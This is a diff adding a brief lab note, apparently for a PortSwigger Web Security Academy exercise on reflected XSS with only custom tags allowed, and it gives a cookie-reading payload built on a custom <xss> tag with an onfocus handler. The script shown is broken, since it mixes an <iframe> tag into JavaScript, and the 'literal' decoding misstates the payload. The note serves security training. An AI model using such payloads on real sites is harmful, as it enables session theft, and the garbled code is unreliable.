@@ -1,0 +1,12 @@
+### LAB: Reflected XSS into HTML context with all tags blocked except custom ones
+1. Go to the exploit server 
+2. inject this payload into the body:
+	<script>
+            location = <iframe location = 'https://YOUR-LAB-ID.web-security-academy.net/?search=%3Cxss+id%3Dx+onfocus%3Dalert%28document.cookie%29%20tabindex=1%3E#x';>
+        </script>
+3.this payload literally translates to:
+	<script>
+		location = <iframe location = 'https://YOUR-LAB-ID.web-security-academy.net/?
+		xss id=x onfocus=alert(document.cookie) tabindex=1>#x
+
+
